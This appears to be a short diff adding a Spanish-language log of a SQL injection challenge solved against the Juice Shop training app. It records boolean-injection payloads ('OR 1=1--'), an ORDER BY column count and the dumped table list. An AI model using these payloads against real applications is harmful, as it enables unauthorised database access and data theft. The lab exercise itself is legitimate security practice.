@@ -1,0 +1,5 @@
+CONTROL zzz')) OR 1=2-- -> 0 filas
+ORACULO zzz')) OR 1=1-- -> 56 filas
+COLUMNAS ORDER BY 10 -> 200, ORDER BY 11 -> 500
+ATAQUE  tablas: Addresses, BasketItems, Baskets, Captchas, Cards, ChallengeDependencies, Challenges, Complaints, Deliveries, Feedbacks, Hints, ImageCaptchas, Memories, Passkeys, PrivacyRequests, Products, Quantities, Recycles, SecurityAnswers, SecurityQuestions, Users, Wallets, sqlite_sequence
+RETO Database Schema: RESUELTO
